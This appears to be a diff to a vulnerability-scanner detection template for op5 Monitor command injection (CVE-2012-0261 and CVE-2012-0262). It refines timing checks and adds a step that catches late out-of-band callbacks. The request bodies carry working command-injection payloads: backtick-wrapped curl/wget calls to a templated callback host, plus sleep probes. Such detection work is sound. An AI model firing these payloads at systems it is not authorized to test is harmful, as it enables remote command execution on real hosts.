@@ -23,8 +23,9 @@
 #   2. Time differential (QoD 75, when OOB is off, did not fire, or the token
 #      was already used by the other endpoint). A `sleep 0` control must answer
 #      (not 404) in under 3 s, `sleep 6` must take >= control + 5 s and
-#      `sleep 3` must take >= control + 2.5 s but less than the 6 s probe —
-#      a uniformly slow host cannot satisfy all three. Limit: `duration_ms`
+#      `sleep 3` must take >= control + 2.5 s, under control + 5.5 s and at least 2 s
+#      less than the 6 s probe —
+#      a uniformly slow or tarpitting host cannot satisfy all of them. Limit: `duration_ms`
 #      stops at the response headers, so a server that flushed its headers
 #      before running the command would be missed (no false positive).
 #
@@ -75,6 +76,11 @@ steps:
   - id: init-lic-done
     action: set_var
     var_name: lic_done
+    var_value: false
+
+  - id: init-lic-late
+    action: set_var
+    var_name: lic_late_hit
     var_value: false
 
   - id: init-wel-ok
@@ -129,7 +135,7 @@ steps:
     condition: "lic_ok == true && oob_enabled"
     headers:
       Content-Type: "application/x-www-form-urlencoded"
-    body: "timestamp=1317050333%60curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60&action=install&install=Install"
+    body: "timestamp=1317050333%60curl%20-s%20-m%205%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20wget%20-q%20-T%205%20-t%201%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60&action=install&install=Install"
     store_as: lic_oob_req
 
   - id: lic-wait-callback
@@ -180,7 +186,7 @@ steps:
     action: match
     source: lic_slow3.body
     pattern: "[\\s\\S]*"
-    condition: "lic_ok == true && lic_done == false && lic_slow3.duration_ms >= lic_ctrl.duration_ms + 2500 && lic_slow3.duration_ms < lic_slow6.duration_ms"
+    condition: "lic_ok == true && lic_done == false && lic_slow3.duration_ms >= lic_ctrl.duration_ms + 2500 && lic_slow3.duration_ms < lic_ctrl.duration_ms + 5500 && lic_slow3.duration_ms + 2000 <= lic_slow6.duration_ms"
     on_match:
       finding:
         cves: [CVE-2012-0261]
@@ -188,6 +194,34 @@ steps:
         confidence_delta: 0.62
         qod: 75
         evidence: "op5 license.php command injection confirmed by timing: control `sleep 0` in the timestamp parameter answered in {{lic_ctrl.duration_ms}} ms, `sleep 6` in {{lic_slow6.duration_ms}} ms and `sleep 3` in {{lic_slow3.duration_ms}} ms (delay scales with the injected argument)"
+      set_vars:
+        lic_done: true
+
+  # A license.php callback that arrives after lic-wait-callback gave up is
+  # still license.php's (only it has injected so far): pick it up here so the
+  # welcome branch never credits it to CVE-2012-0262.
+  - id: lic-late-callback
+    action: wait_oob
+    oob_timeout_secs: 2
+    condition: "lic_ok == true && oob_enabled && oob_used == false"
+    store_as: lic_late
+    on_success:
+      set_vars:
+        oob_used: true
+        lic_late_hit: true
+
+  - id: lic-late-finding
+    action: match
+    source: lic_late
+    pattern: "[\\s\\S]*"
+    condition: "lic_late_hit == true && lic_done == false"
+    on_match:
+      finding:
+        cves: [CVE-2012-0261]
+        title: "op5 Monitor license.php Command Injection (CVE-2012-0261)"
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "op5 license.php command injection confirmed: the curl/wget injected in the timestamp parameter fetched the per-run OOB URL, whose token only a shell could rebuild from its $()-split form (late HTTP callback received)"
       set_vars:
         lic_done: true
 
@@ -225,7 +259,7 @@ steps:
     condition: "wel_ok == true && oob_enabled && oob_used == false"
     headers:
       Content-Type: "application/x-www-form-urlencoded"
-    body: "do=do=Login&password=%60curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60"
+    body: "do=do=Login&password=%60curl%20-s%20-m%205%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20wget%20-q%20-T%205%20-t%201%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60"
     store_as: wel_oob_req
 
   - id: wel-wait-callback
@@ -274,7 +308,7 @@ steps:
     action: match
     source: wel_slow3.body
     pattern: "[\\s\\S]*"
-    condition: "wel_ok == true && wel_done == false && wel_slow3.duration_ms >= wel_ctrl.duration_ms + 2500 && wel_slow3.duration_ms < wel_slow6.duration_ms"
+    condition: "wel_ok == true && wel_done == false && wel_slow3.duration_ms >= wel_ctrl.duration_ms + 2500 && wel_slow3.duration_ms < wel_ctrl.duration_ms + 5500 && wel_slow3.duration_ms + 2000 <= wel_slow6.duration_ms"
     on_match:
       finding:
         cves: [CVE-2012-0262]
